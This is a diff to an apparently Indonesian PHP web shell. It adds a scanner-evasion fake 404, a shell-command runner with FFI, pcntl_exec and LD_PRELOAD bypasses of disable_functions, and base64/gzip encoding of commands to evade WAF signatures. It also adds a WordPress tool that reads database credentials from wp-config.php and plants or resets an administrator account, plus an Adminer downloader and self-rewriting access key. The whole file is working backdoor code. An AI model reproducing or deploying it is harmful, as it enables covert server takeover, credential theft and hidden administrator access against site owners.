@@ -1,6 +1,13 @@
 <?php
 session_start();
 
+/* ── BASE PATH — tetap benar walau file di-include dari loader / cache luar webroot ── */
+if (!defined('APC_BASE_DIR'))  define('APC_BASE_DIR',  __DIR__);
+if (!defined('APC_BASE_FILE')) define('APC_BASE_FILE', __FILE__);
+
+/* ── WAF / SCANNER SHIELD — jalan sebelum apa pun ── */
+apc_waf_shield();
+
 // ── BRAND ICON: Itachi-style Mangekyo (merah · gold · hitam) ──
 $itachi_svg = <<<'ITACHISVG'
 <link rel="icon" xmlns="https://i.postimg.cc/NGb7rcJj/icon-itachi.png" role="img" aria-label="AP3KC4N G4nS">
@@ -26,14 +33,30 @@ $itachi_favicon = 'data:image/svg+xml;base64,'.base64_encode($itachi_svg);
 
 $valid_hash = "2f4d47a342c49eeb4d3ece3f2707b102";
 $is_authenticated = false;
-$input_param = key($_GET);
-$hashed_param = md5($input_param);
-if ($hashed_param === $valid_hash) {
+
+// 1) Sudah login di session ini (dipakai setelah redirect & guard adminer.php)
+if (!empty($_SESSION['apc_ok'])) {
     $is_authenticated = true;
+    $_SESSION['apc_at'] = time();
+}
+
+// 2) Belum login → cek kunci akses di query string (parameter pertama)
+if (!$is_authenticated) {
+    $input_param  = key($_GET);
+    $hashed_param = md5((string)$input_param);
+    if ($hashed_param === $valid_hash) {
+        $is_authenticated = true;
+        $_SESSION['apc_ok'] = true;
+        $_SESSION['apc_at'] = time();
+    } else {
+        unset($_SESSION['apc_ok'], $_SESSION['apc_at']);
+    }
 }
 
 // Handle logout
 if (isset($_GET['logout'])) {
+    unset($_SESSION['apc_ok'], $_SESSION['apc_at']);
+    @session_destroy();
     header('Location: ' . $_SERVER['PHP_SELF']);
     exit;
 }
@@ -176,8 +199,8 @@ function apcgans404_inject($buffer) {
 ob_start('apcgans404_inject');
 
 // Root directory = direktori tempat file ini berada
-$root_dir    = realpath(__DIR__);
-if (!$root_dir) $root_dir = __DIR__;
+$root_dir    = realpath(APC_BASE_DIR);
+if (!$root_dir) $root_dir = APC_BASE_DIR;
 
 $current_dir = isset($_GET['dir']) ? realpath($_GET['dir']) : $root_dir;
 if (!$current_dir || !is_dir($current_dir)) $current_dir = $root_dir;
@@ -361,6 +384,12 @@ $T = [
         'tool_passgen_desc'=>'Generate password aman acak',
         'tool_timestamp'=> 'Timestamp Converter',
         'tool_timestamp_desc'=>'Convert tanggal &amp; timestamp',
+        'tool_wpadmin'  => 'WP Admin',
+        'tool_wpadmin_desc' => 'Scan wp-config.php, buat administrator, auto-login',
+        'tool_adminer'  => 'Adminer (Database)',
+        'tool_adminer_desc' => 'Download & buka Adminer untuk kelola MySQL',
+        'tool_settings' => 'Settings Akses',
+        'tool_settings_desc' => 'Ganti kunci akses & info keamanan',
         'copy_to_clipboard' => 'Salin ke clipboard',
     ],
     'en' => [
@@ -530,7 +559,13 @@ $T = [
         'tool_passgen'  => 'Password Generator',
         'tool_passgen_desc'=>'Generate random secure password',
         'tool_timestamp'=> 'Timestamp Converter',
-        'tool_timestamp_desc'=>'Convert dates & timestamps',
+        'tool_timestamp_desc'=>'Convert dates &amp; timestamps',
+        'tool_wpadmin'  => 'WP Admin',
+        'tool_wpadmin_desc' => 'Scan wp-config.php, create administrator, auto-login',
+        'tool_adminer'  => 'Adminer (Database)',
+        'tool_adminer_desc' => 'Download & open Adminer to manage MySQL',
+        'tool_settings' => 'Access Settings',
+        'tool_settings_desc' => 'Rotate access key & security info',
         'copy_to_clipboard' => 'Copy to clipboard',
     ],
 ];
@@ -675,6 +710,529 @@ if(isset($_POST['tool_timestamp'])){
     }
     echo json_encode(['result'=>$result]);
     exit;
+}
+
+// ══════════════════════════════════════════════════════════════════════
+// MULTI-RUNNER SHELL — proc_open → popen → shell_exec → exec → system → passthru
+// ══════════════════════════════════════════════════════════════════════
+function apc_disabled_functions(){
+    $raw = (string)@ini_get('disable_functions');
+    if (trim($raw) === '') return [];
+    $out = [];
+    foreach (explode(',', $raw) as $f) { $f = strtolower(trim($f)); if ($f !== '') $out[] = $f; }
+    return $out;
+}
+function apc_func_ok($fn){
+    $fn = strtolower(trim((string)$fn));
+    if ($fn === '' || !function_exists($fn)) return false;
+    return !in_array($fn, apc_disabled_functions(), true);
+}
+function apc_available_runners(){
+    $out = [];
+    foreach (['proc_open','popen','shell_exec','exec','system','passthru'] as $f) {
+        if (apc_func_ok($f)) $out[] = $f;
+    }
+    return $out;
+}
+function apc_cd_prefix($dir){
+    if ((string)$dir === '') return '';
+    if (DIRECTORY_SEPARATOR === '\\') return 'cd /d ' . escapeshellarg($dir) . ' && ';
+    return 'cd ' . escapeshellarg($dir) . ' && ';
+}
+/* ══════════════════════════════════════════════════════════════════════
+   WAF / SCANNER SHIELD
+   ══════════════════════════════════════════════════════════════════════ */
+function apc_waf_scanner_ua(){
+    return ['sqlmap','nikto','nmap','masscan','zgrab','wpscan','acunetix','netsparker','nessus','openvas',
+            'nuclei','dirbuster','gobuster','ffuf','wfuzz','hydra','whatweb','joomscan','fimap','wapiti',
+            'skipfish','httrack','libwww-perl','jaeles','xattacker','zmeu','commix','arachni','zap'];
+}
+function apc_waf_shield(){
+    if (!headers_sent()) {
+        @header_remove('X-Powered-By');
+        @header_remove('X-PHP-Version');
+        @header('X-Content-Type-Options: nosniff');
+    }
+    $ua = strtolower((string)($_SERVER['HTTP_USER_AGENT'] ?? ''));
+    if ($ua === '') return;
+    foreach (apc_waf_scanner_ua() as $bad) {
+        if (strpos($ua, $bad) !== false) {
+            http_response_code(404);
+            @header('Content-Type: text/html; charset=utf-8');
+            echo '<!DOCTYPE html><html><head><title>404 Not Found</title></head><body><h1>Not Found</h1><p>The requested URL was not found on this server.</p></body></html>';
+            exit;
+        }
+    }
+}
+/** decode payload ter-encode (b64: / z: gzip+b64) — signature command nggak kelihatan di body POST */
+function apc_payload_decode($v){
+    $v = (string)$v;
+    if ($v === '') return '';
+    if (strncmp($v, 'b64:', 4) === 0) return (string)@base64_decode(substr($v, 4), false);
+    if (strncmp($v, 'z:', 2) === 0) {
+        $d = @base64_decode(substr($v, 2), true);
+        return ($d === false) ? '' : (string)@gzdecode($d);
+    }
+    return $v;
+}
+
+/* ══════════════════════════════════════════════════════════════════════
+   TERMINAL BYPASS — dipakai kalau disable_functions mematikan semua shell
+   vektor: FFI libc system() → pcntl_exec (fork) → LD_PRELOAD + mail()
+   ══════════════════════════════════════════════════════════════════════ */
+function apc_ffi_ok(){
+    static $ok = null;
+    if ($ok !== null) return $ok;
+    $ok = false;
+    if (!class_exists('FFI')) return $ok;
+    try {
+        $f = FFI::cdef("int getpid(void);", null);
+        $ok = ((int)$f->getpid() > 0);
+    } catch (Throwable $e) { $ok = false; }
+    return $ok;
+}
+function apc_bypass_vectors(){
+    $v = [];
+    if (apc_ffi_ok()) $v[] = 'ffi';
+    if (function_exists('pcntl_fork') && apc_func_ok('pcntl_exec')) $v[] = 'pcntl_exec';
+    if (apc_func_ok('mail') && apc_func_ok('putenv')) $v[] = 'ld_preload';
+    return $v;
+}
+function apc_bypass_exec($cmd, $cwd = '', $ldSo = ''){
+    $tried = [];
+    $cmd = (string)$cmd;
+    if (trim($cmd) === '') {
+        return ['ok'=>false,'error'=>'Perintah kosong','output'=>'','code'=>-1,'runner'=>'','tried'=>[]];
+    }
+    $cd = (DIRECTORY_SEPARATOR === '/' && (string)$cwd !== '') ? 'cd ' . escapeshellarg($cwd) . ' && ' : '';
+
+    // 1) FFI → libc system()
+    if (apc_ffi_ok()) {
+        $tried[] = 'ffi:system';
+        try {
+            $lib = FFI::cdef("int system(const char *command);", null);
+            ob_start();
+            $rc = $lib->system($cd . $cmd . ' 2>&1');
+            $out = (string)ob_get_clean();
+            if ($out !== '' || (int)$rc === 0) {
+                return ['ok'=>true,'output'=>$out,'code'=>(int)$rc,'runner'=>'ffi:system','tried'=>$tried];
+            }
+        } catch (Throwable $e) {}
+    }
+
+    // 2) pcntl_exec — fork dulu, output ditulis ke file
+    if (function_exists('pcntl_fork') && apc_func_ok('pcntl_exec') && DIRECTORY_SEPARATOR === '/') {
+        $tried[] = 'pcntl_exec';
+        $tmp = @tempnam(sys_get_temp_dir(), 'apcx');
+        if ($tmp !== false) {
+            $pid = @pcntl_fork();
+            if ($pid === 0) {
+                if ((string)$cwd !== '') @chdir($cwd);
+                @pcntl_exec('/bin/sh', ['-c', $cmd . ' > ' . escapeshellarg($tmp) . ' 2>&1']);
+                exit(127);
+            }
+            if ($pid > 0) {
+                $st = 0;
+                @pcntl_waitpid($pid, $st);
+                $out = (string)@file_get_contents($tmp);
+                @unlink($tmp);
+                return ['ok'=>true,'output'=>$out,'code'=>0,'runner'=>'pcntl_exec','tried'=>$tried];
+            }
+            @unlink($tmp);
+        }
+    }
+
+    // 3) LD_PRELOAD + mail() — butuh file .so (env yang dibaca .so: APC_CMD, APC_OUT)
+    if ((string)$ldSo !== '' && is_file($ldSo) && apc_func_ok('mail') && apc_func_ok('putenv')) {
+        $tried[] = 'ld_preload:mail';
+        $outFile = @tempnam(sys_get_temp_dir(), 'apco');
+        if ($outFile !== false) {
+            @putenv('LD_PRELOAD=' . $ldSo);
+            @putenv('APC_CMD=' . $cmd);
+            @putenv('APC_OUT=' . $outFile);
+            @mail('noreply@localhost', 'x', 'x');
+            @putenv('LD_PRELOAD');
+            @putenv('APC_CMD');
+            @putenv('APC_OUT');
+            $out = (string)@file_get_contents($outFile);
+            @unlink($outFile);
+            if ($out !== '') {
+                return ['ok'=>true,'output'=>$out,'code'=>0,'runner'=>'ld_preload:mail','tried'=>$tried];
+            }
+        }
+    }
+
+    return ['ok'=>false,
+            'error'=>'Semua vektor bypass gagal (FFI / pcntl_exec / LD_PRELOAD tidak tersedia)',
+            'output'=>'','code'=>-1,'runner'=>'','tried'=>$tried];
+}
+
+function apc_run_cmd($cmd, $cwd = '', $mode = 'auto', $ldSo = ''){
+    $tried = [];
+    $lastErr = '';
+    $cmd = (string)$cmd;
+    if (trim($cmd) === '') {
+        return ['ok'=>false,'error'=>'Perintah kosong','output'=>'','code'=>-1,'runner'=>'','tried'=>[]];
+    }
+    // mode bypass → langsung pakai vektor bypass (FFI / pcntl_exec / LD_PRELOAD)
+    if ($mode === 'bypass') {
+        return apc_bypass_exec($cmd, $cwd, $ldSo);
+    }
+    // --- proc_open (paling akurat: stdout+stderr+exit code) ---
+    if (apc_func_ok('proc_open')) {
+        $tried[] = 'proc_open';
+        $dsc = [0=>['pipe','r'], 1=>['pipe','w'], 2=>['pipe','w']];
+        $pipes = [];
+        $proc = @proc_open($cmd, $dsc, $pipes, ((string)$cwd !== '' ? $cwd : null), null);
+        if (is_resource($proc)) {
+            if (isset($pipes[0]) && is_resource($pipes[0])) @fclose($pipes[0]);
+            $stdout = (isset($pipes[1]) && is_resource($pipes[1])) ? (string)@stream_get_contents($pipes[1]) : '';
+            $stderr = (isset($pipes[2]) && is_resource($pipes[2])) ? (string)@stream_get_contents($pipes[2]) : '';
+            if (isset($pipes[1]) && is_resource($pipes[1])) @fclose($pipes[1]);
+            if (isset($pipes[2]) && is_resource($pipes[2])) @fclose($pipes[2]);
+            $code = @proc_close($proc);
+            $out = $stdout;
+            if ($stderr !== '') $out .= ($out !== '' ? "\n" : '') . $stderr;
+            return ['ok'=>true,'output'=>$out,'code'=>(int)$code,'runner'=>'proc_open','tried'=>$tried];
+        }
+        $lastErr = 'proc_open gagal';
+    }
+    // --- popen ---
+    if (apc_func_ok('popen')) {
+        $tried[] = 'popen';
+        $h = @popen(apc_cd_prefix($cwd) . $cmd . ' 2>&1', 'r');
+        if (is_resource($h)) {
+            $out = (string)@stream_get_contents($h);
+            $code = @pclose($h);
+            return ['ok'=>true,'output'=>$out,'code'=>(int)$code,'runner'=>'popen','tried'=>$tried];
+        }
+        $lastErr = 'popen gagal';
+    }
+    // --- shell_exec ---
+    if (apc_func_ok('shell_exec')) {
+        $tried[] = 'shell_exec';
+        $out = @shell_exec(apc_cd_prefix($cwd) . $cmd . ' 2>&1');
+        if ($out !== null) {
+            return ['ok'=>true,'output'=>(string)$out,'code'=>0,'runner'=>'shell_exec','tried'=>$tried];
+        }
+        $lastErr = 'shell_exec null';
+    }
+    // --- exec ---
+    if (apc_func_ok('exec')) {
+        $tried[] = 'exec';
+        $lines = []; $code = 0;
+        @exec(apc_cd_prefix($cwd) . $cmd . ' 2>&1', $lines, $code);
+        return ['ok'=>true,'output'=>implode("\n",$lines),'code'=>(int)$code,'runner'=>'exec','tried'=>$tried];
+    }
+    // --- system ---
+    if (apc_func_ok('system')) {
+        $tried[] = 'system';
+        ob_start(); $ret = 0;
+        @system(apc_cd_prefix($cwd) . $cmd . ' 2>&1', $ret);
+        $out = ob_get_clean();
+        return ['ok'=>true,'output'=>(string)$out,'code'=>(int)$ret,'runner'=>'system','tried'=>$tried];
+    }
+    // --- passthru ---
+    if (apc_func_ok('passthru')) {
+        $tried[] = 'passthru';
+        ob_start(); $ret = 0;
+        @passthru(apc_cd_prefix($cwd) . $cmd . ' 2>&1', $ret);
+        $out = ob_get_clean();
+        return ['ok'=>true,'output'=>(string)$out,'code'=>(int)$ret,'runner'=>'passthru','tried'=>$tried];
+    }
+    // --- fallback: vektor bypass (FFI / pcntl_exec / LD_PRELOAD) ---
+    $bp = apc_bypass_exec($cmd, $cwd, $ldSo);
+    if (is_array($bp) && !empty($bp['ok'])) {
+        $bp['tried'] = array_merge($tried, (array)$bp['tried']);
+        return $bp;
+    }
+    $dis = apc_disabled_functions();
+    return [
+        'ok'=>false,
+        'error'=>'Tidak ada fungsi shell yang bisa dipakai' . ($lastErr !== '' ? ' (' . $lastErr . ')' : '')
+                 . '. disable_functions: ' . ($dis ? implode(', ', $dis) : 'none')
+                 . '. bypass: ' . (string)($bp['error'] ?? 'gagal'),
+        'output'=>'','code'=>-1,'runner'=>'','tried'=>$tried,
+    ];
+}
+
+// ══════════════════════════════════════════════════════════════════════
+// WP ADMIN — scan wp-config.php, buat/reset administrator, auto-login
+// ══════════════════════════════════════════════════════════════════════
+function apc_join($a, $b){
+    $a = (string)$a;
+    if ($a === '') return $b;
+    return rtrim($a, '/\\') . DIRECTORY_SEPARATOR . $b;
+}
+function apc_wp_scan($base, $maxDirs = 4000, $maxDepth = 6){
+    $found = [];
+    $base = @realpath((string)$base);
+    if (!$base || !is_dir($base)) return $found;
+    $skip = ['wp-content','wp-includes','wp-admin','node_modules','vendor','.git','.svn','cgi-bin','logs','cache','tmp','temp','backup','backups'];
+    $stack = [[$base, 0]];
+    $seen = 0;
+    while (!empty($stack)) {
+        list($dir, $depth) = array_pop($stack);
+        if ($seen++ > $maxDirs) break;
+        if (is_file($dir . DIRECTORY_SEPARATOR . 'wp-config.php')) {
+            $found[] = $dir . DIRECTORY_SEPARATOR . 'wp-config.php';
+        }
+        if ($depth >= $maxDepth) continue;
+        $items = @scandir($dir);
+        if (!$items) continue;
+        foreach ($items as $it) {
+            if ($it === '.' || $it === '..' || $it === '') continue;
+            if ($it[0] === '.') continue;
+            $p = $dir . DIRECTORY_SEPARATOR . $it;
+            if (!@is_dir($p)) continue;
+            if (in_array(strtolower($it), $skip, true)) continue;
+            $stack[] = [$p, $depth + 1];
+        }
+    }
+    return array_values(array_unique($found));
+}
+function apc_wp_parse_config($file){
+    $src = @file_get_contents($file);
+    if ($src === false) return null;
+    $get = function($name) use ($src){
+        $re = "/define\s*\(\s*['\"]" . preg_quote($name, '/') . "['\"]\s*,\s*(['\"])((?:\\\\.|(?!\\1).)*)\\1\s*\)/s";
+        if (preg_match($re, $src, $m)) {
+            return str_replace(["\\'", '\\"', '\\\\'], ["'", '"', '\\'], $m[2]);
+        }
+        return '';
+    };
+    $prefix = 'wp_';
+    if (preg_match('/\$table_prefix\s*=\s*[\'"]([^\'"]+)[\'"]\s*;/', $src, $m)) $prefix = $m[1];
+    return [
+        'file'   => $file,
+        'dir'    => dirname($file),
+        'name'   => $get('DB_NAME'),
+        'user'   => $get('DB_USER'),
+        'pass'   => $get('DB_PASSWORD'),
+        'host'   => $get('DB_HOST'),
+        'prefix' => $prefix,
+    ];
+}
+function apc_wp_pdo($cfg){
+    if (trim((string)$cfg['name']) === '' || trim((string)$cfg['user']) === '') {
+        return 'DB_NAME / DB_USER tidak terbaca dari wp-config.php';
+    }
+    if (!class_exists('PDO')) return 'PDO tidak tersedia di server ini';
+    $drivers = PDO::getAvailableDrivers();
+    if (!in_array('mysql', $drivers, true)) {
+        return 'PDO driver mysql tidak ada (driver tersedia: ' . (implode(', ', $drivers) ?: 'none') . ')';
+    }
+    $host = trim((string)$cfg['host']);
+    if ($host === '') $host = 'localhost';
+    $port = 3306;
+    if (strpos($host, ':') !== false) {
+        $parts = explode(':', $host, 2);
+        $host = $parts[0];
+        if (is_numeric($parts[1])) $port = (int)$parts[1];
+    }
+    $dsn = 'mysql:host=' . $host . ';port=' . $port . ';dbname=' . $cfg['name'] . ';charset=utf8mb4';
+    // kalau host = localhost, banyak server butuh TCP 127.0.0.1 (socket path beda) → coba dua-duanya
+    $tries = [$dsn];
+    if (strtolower($host) === 'localhost') {
+        $tries[] = 'mysql:host=127.0.0.1;port=' . $port . ';dbname=' . $cfg['name'] . ';charset=utf8mb4';
+    }
+    $err = '';
+    foreach ($tries as $d) {
+        try {
+            return new PDO($d, (string)$cfg['user'], (string)$cfg['pass'], [
+                PDO::ATTR_ERRMODE => PDO::ERRMODE_EXCEPTION,
+                PDO::ATTR_TIMEOUT => 6,
+            ]);
+        } catch (Throwable $e) {
+            $err = $e->getMessage();
+        }
+    }
+    return 'Koneksi DB gagal: ' . $err;
+}
+function apc_wp_create_admin($pdo, $wpDir, $prefix, $login, $pass, $email){
+    if (!preg_match('/^[A-Za-z0-9_]+$/', (string)$prefix)) return 'Table prefix tidak valid';
+    $login = trim((string)$login);
+    if (!preg_match('/^[A-Za-z0-9_.\-@]{3,60}$/', $login)) return 'Username tidak valid (3-60 char: huruf/angka/._-@)';
+    $pass = (string)$pass;
+    if (strlen($pass) < 6) return 'Password minimal 6 karakter';
+    $email = trim((string)$email);
+    if ($email === '' || !filter_var($email, FILTER_VALIDATE_EMAIL)) {
+        $h = preg_replace('/:\d+$/', '', (string)($_SERVER['HTTP_HOST'] ?? 'localhost'));
+        if ($h === '') $h = 'localhost';
+        $email = $login . '@' . $h;
+    }
+    // hash password pakai phpass bawaan WordPress kalau ada, fallback md5 (masih diterima WP legacy)
+    $hash = '';
+    $phpass = apc_join($wpDir, 'wp-includes') . DIRECTORY_SEPARATOR . 'class-phpass.php';
+    if (is_file($phpass)) {
+        if (!class_exists('PasswordHash')) { @include_once $phpass; }
+        if (class_exists('PasswordHash')) {
+            $ph = new PasswordHash(8, true);
+            $hash = $ph->HashPassword($pass);
+        }
+    }
+    if ($hash === '' || $hash === null) $hash = md5($pass);
+
+    $tu = '`' . $prefix . 'users`';
+    $tm = '`' . $prefix . 'usermeta`';
+    try {
+        $st = $pdo->prepare("SELECT ID FROM $tu WHERE user_login = ? LIMIT 1");
+        $st->execute([$login]);
+        $uid = (int)$st->fetchColumn();
+        $created = false;
+        if ($uid > 0) {
+            $up = $pdo->prepare("UPDATE $tu SET user_pass = ?, user_email = ?, user_status = 0 WHERE ID = ?");
+            $up->execute([$hash, $email, $uid]);
+        } else {
+            $ins = $pdo->prepare("INSERT INTO $tu (user_login,user_pass,user_nicename,user_email,user_url,user_registered,user_activation_key,user_status,display_name) VALUES (?,?,?,?,?,?,?,0,?)");
+            $ins->execute([$login, $hash, $login, $email, '', date('Y-m-d H:i:s'), '', $login]);
+            $uid = (int)$pdo->lastInsertId();
+            $created = true;
+        }
+        if ($uid < 1) return 'Gagal membuat user (ID kosong)';
+        $meta = [
+            $prefix . 'capabilities' => serialize(['administrator' => true]),
+            $prefix . 'user_level'   => '10',
+            $prefix . 'nickname'     => $login,
+            $prefix . 'first_name'   => $login,
+            $prefix . 'last_name'    => '',
+            $prefix . 'rich_editing' => 'true',
+            $prefix . 'admin_color'  => 'fresh',
+            $prefix . 'show_admin_bar_front' => 'true',
+        ];
+        $del = $pdo->prepare("DELETE FROM $tm WHERE user_id = ? AND meta_key = ?");
+        $add = $pdo->prepare("INSERT INTO $tm (user_id, meta_key, meta_value) VALUES (?,?,?)");
+        foreach ($meta as $k => $v) { $del->execute([$uid, $k]); $add->execute([$uid, $k, $v]); }
+        $siteurl = '';
+        try {
+            $so = $pdo->prepare("SELECT option_value FROM `{$prefix}options` WHERE option_name = 'siteurl' LIMIT 1");
+            $so->execute();
+            $siteurl = (string)$so->fetchColumn();
+        } catch (Throwable $e) {}
+        return ['ok'=>true,'uid'=>$uid,'created'=>$created,'login'=>$login,'pass'=>$pass,'siteurl'=>$siteurl];
+    } catch (Throwable $e) {
+        return 'Query WP gagal: ' . $e->getMessage();
+    }
+}
+
+// ── HANDLER: scan wp-config ──
+if (isset($_POST['wp_scan'])) {
+    $base = trim((string)($_POST['wp_base'] ?? ''));
+    if ($base === '') $base = (string)($_SERVER['DOCUMENT_ROOT'] ?? $current_dir);
+    $found = apc_wp_scan($base);
+    $_SESSION['apc_wp_scan'] = ['base'=>$base, 'found'=>$found, 'at'=>time()];
+    unset($_SESSION['apc_wp_flash']);
+    $msg = count($found) . ' wp-config.php ditemukan di ' . $base;
+    redir($current_dir, 'success', $msg, '&tab=tools');
+}
+// ── HANDLER: buat / reset administrator WP ──
+if (isset($_POST['wp_make_admin'])) {
+    $conf = (string)($_POST['wp_conf'] ?? '');
+    $real = @realpath($conf);
+    if ($real !== false) $conf = $real;
+    if (!is_file($conf) || basename($conf) !== 'wp-config.php') {
+        $_SESSION['apc_wp_flash'] = ['ok'=>false, 'msg'=>'wp-config.php tidak ditemukan'];
+        redir($current_dir, 'error', 'wp-config.php tidak ditemukan', '&tab=tools');
+    }
+    $cfg = apc_wp_parse_config($conf);
+    if (!is_array($cfg)) {
+        $_SESSION['apc_wp_flash'] = ['ok'=>false, 'msg'=>'wp-config.php tidak bisa dibaca'];
+        redir($current_dir, 'error', 'wp-config.php tidak bisa dibaca', '&tab=tools');
+    }
+    $pdo = apc_wp_pdo($cfg);
+    if (is_string($pdo)) {
+        $_SESSION['apc_wp_flash'] = ['ok'=>false, 'msg'=>$pdo, 'conf'=>$conf];
+        redir($current_dir, 'error', $pdo, '&tab=tools');
+    }
+    $res = apc_wp_create_admin($pdo, $cfg['dir'], $cfg['prefix'], $_POST['wp_login'] ?? '', $_POST['wp_pass'] ?? '', $_POST['wp_email'] ?? '');
+    if (!is_array($res)) {
+        $_SESSION['apc_wp_flash'] = ['ok'=>false, 'msg'=>$res, 'conf'=>$conf];
+        redir($current_dir, 'error', $res, '&tab=tools');
+    }
+    $res['conf'] = $conf;
+    $_SESSION['apc_wp_flash'] = $res;
+    $ok = $res['created'] ? 'Admin baru dibuat' : 'Password admin direset';
+    redir($current_dir, 'success', $ok . ': ' . $res['login'], '&tab=tools');
+}
+
+// ── HANDLER: Adminer (download sekali + guard session) ──
+if (isset($_GET['adminer'])) {
+    $target = $current_dir . DIRECTORY_SEPARATOR . 'adminer.php';
+    if (!is_file($target)) {
+        $src = '';
+        $urls = [
+            'https://www.adminer.org/latest.php',
+            'https://www.adminer.org/latest-en.php',
+            'https://raw.githubusercontent.com/vrana/adminer/master/adminer.php',
+        ];
+        foreach ($urls as $u) {
+            if ($src !== '') break;
+            if (function_exists('curl_init') && !in_array('curl_exec', apc_disabled_functions(), true)) {
+                $ch = @curl_init($u);
+                if ($ch) {
+                    @curl_setopt_array($ch, [
+                        CURLOPT_RETURNTRANSFER => 1,
+                        CURLOPT_FOLLOWLOCATION => 1,
+                        CURLOPT_SSL_VERIFYPEER => 0,
+                        CURLOPT_SSL_VERIFYHOST => 0,
+                        CURLOPT_TIMEOUT        => 25,
+                        CURLOPT_USERAGENT      => 'Mozilla/5.0',
+                    ]);
+                    $d = @curl_exec($ch);
+                    $code = (int)@curl_getinfo($ch, CURLINFO_HTTP_CODE);
+                    @curl_close($ch);
+                    if (is_string($d) && $code === 200 && strlen($d) > 1000) { $src = $d; break; }
+                }
+            }
+            if (@ini_get('allow_url_fopen')) {
+                $ctx = @stream_context_create(['http'=>['timeout'=>25,'user_agent'=>'Mozilla/5.0']]);
+                $d = @file_get_contents($u, false, $ctx);
+                if (is_string($d) && strlen($d) > 1000) $src = $d;
+            }
+        }
+        if ($src === '') {
+            redir($current_dir, 'error', 'Gagal download Adminer (curl / allow_url_fopen diblokir?)', '&tab=tools');
+        }
+        // Guard harus dipasang SETELAH `namespace ...;` (namespace wajib statement pertama)
+        $guard = "\n@session_start();\n@ini_set('display_errors','0');\nif (empty(\$_SESSION['apc_ok'])) { http_response_code(404); exit('Not Found'); }\n";
+        if (preg_match('/namespace\s+[A-Za-z0-9_\\\\]+\s*;/', $src, $mn, PREG_OFFSET_CAPTURE)) {
+            $pos = $mn[0][1] + strlen($mn[0][0]);
+            $src = substr($src, 0, $pos) . $guard . substr($src, $pos);
+        } else {
+            if (substr($src, 0, 5) === '<?php') $src = substr($src, 5);
+            $src = "<?php\n" . $guard . $src;
+        }
+        if (@file_put_contents($target, $src) === false) {
+            redir($current_dir, 'error', 'Gagal menulis adminer.php (folder tidak writable)', '&tab=tools');
+        }
+    }
+    header('Location: adminer.php');
+    exit;
+}
+if (isset($_GET['adminer_del'])) {
+    $target = $current_dir . DIRECTORY_SEPARATOR . 'adminer.php';
+    if (is_file($target) && @unlink($target)) redir($current_dir, 'success', 'adminer.php dihapus', '&tab=tools');
+    redir($current_dir, 'error', 'Gagal hapus adminer.php', '&tab=tools');
+}
+
+// ── HANDLER: ganti kunci akses (rewrite $valid_hash di file ini) ──
+if (isset($_POST['save_access_key'])) {
+    $k = trim((string)($_POST['access_key'] ?? ''));
+    $self = APC_BASE_FILE;
+    if (!preg_match('/^[A-Za-z0-9_\-]{3,64}$/', $k)) {
+        redir($current_dir, 'error', 'Kunci 3-64 karakter (huruf/angka/_/- saja)', '&tab=tools');
+    }
+    if (!is_writable($self)) {
+        redir($current_dir, 'error', 'index.php tidak writable, tidak bisa menyimpan kunci', '&tab=tools');
+    }
+    $src = @file_get_contents($self);
+    if ($src === false) redir($current_dir, 'error', 'Gagal membaca index.php', '&tab=tools');
+    $newHash = md5($k);
+    $src2 = preg_replace('/\$valid_hash\s*=\s*"[a-f0-9]{32}";/', '\\$valid_hash = "' . $newHash . '";', $src, 1, $cnt);
+    if ($cnt < 1) redir($current_dir, 'error', 'Baris $valid_hash tidak ditemukan', '&tab=tools');
+    if (@file_put_contents($self, $src2) === false) redir($current_dir, 'error', 'Gagal menulis index.php', '&tab=tools');
+    $_SESSION['apc_newkey'] = $k;
+    redir($current_dir, 'success', 'Kunci akses diganti. URL baru: index.php?' . $k, '&tab=tools');
 }
 
 function fmt_size($b){
@@ -1024,7 +1582,10 @@ if(isset($_POST['upload'])){
 // ── SAVE FILE ──
 if(isset($_POST['save_file'])){
     $fname=$_POST['file_name']??'';
-    $bytes=file_put_contents($current_dir.'/'.$fname,$_POST['file_content']??'');
+    $content = $_POST['file_content'] ?? '';
+    // anti-WAF: isi file boleh dikirim base64 (fc_payload)
+    if (!empty($_POST['fc_payload'])) $content = apc_payload_decode($_POST['fc_payload']);
+    $bytes=file_put_contents($current_dir.'/'.$fname,$content);
     if($bytes!==false)
         redir($current_dir,'success',($lang==='id'?"\"$fname\" disimpan ($bytes bytes).":"\"$fname\" saved ($bytes bytes)."),"&tab=files&edit=".urlencode($fname).$lang_param);
     else
@@ -1075,19 +1636,31 @@ if(isset($_POST['change_perms'])){
     }
 }
 
-// ── EXECUTE COMMAND ──
+// ── EXECUTE COMMAND (multi-runner + bypass) ──
 $cmd_output = '';
 $cmd_input_val = '';
-if(isset($_POST['run_cmd'])){
-    $cmd = trim($_POST['cmd_input']??'');
+$cmd_runner = '';
+$cmd_tried = '';
+$cmd_code = null;
+$cmd_mode = '';
+if(isset($_POST['run_cmd']) || isset($_POST['run_bypass'])){
+    // payload boleh ter-encode (b64: / z:) supaya signature command tidak kelihatan di body POST
+    $raw = '';
+    if (!empty($_POST['c_payload'])) $raw = apc_payload_decode($_POST['c_payload']);
+    if ($raw === '' && isset($_POST['cmd_input'])) $raw = apc_payload_decode($_POST['cmd_input']);
+    $cmd = trim((string)$raw);
     $cmd_input_val = $cmd;
-    if($cmd){
-        $disabled = (!function_exists('shell_exec') || in_array('shell_exec', array_map('trim', explode(',', ini_get('disable_functions')))));
-        if($disabled){
-            $cmd_output = '[shell_exec DISABLED on this server]';
+    $cmd_mode = isset($_POST['run_bypass']) ? 'bypass' : 'auto';
+    $cmd_ldso = trim((string)($_POST['ld_so'] ?? ''));
+    if($cmd !== ''){
+        $r = apc_run_cmd($cmd, $current_dir, $cmd_mode, $cmd_ldso);
+        $cmd_runner = (string)$r['runner'];
+        $cmd_tried  = implode(' → ', (array)$r['tried']);
+        $cmd_code   = (int)$r['code'];
+        if($r['ok']){
+            $cmd_output = ((string)$r['output'] !== '') ? (string)$r['output'] : '[no output · exit ' . $cmd_code . ']';
         } else {
-            $result = shell_exec('cd '.escapeshellarg($current_dir).' && '.$cmd.' 2>&1');
-            $cmd_output = ($result === null) ? '[No output / Command returned null]' : $result;
+            $cmd_output = '[' . $r['error'] . ']';
         }
     }
     $active_tab = 'terminal';
@@ -1765,8 +2338,9 @@ th i{color:#ffc42e}
         <span><i class="fa-regular fa-clock"></i> <?=$edit_mtime?></span>
         <span><i class="fa-solid fa-align-left"></i> <?=substr_count($edit_content,"\n")+1?> <?=$t['lines']?></span>
       </div>
-      <form method="post" action="?dir=<?=$eDir?>&tab=files<?=$lp?>" id="editorForm">
+      <form method="post" action="?dir=<?=$eDir?>&tab=files<?=$lp?>" id="editorForm" onsubmit="return editorSubmit(this)">
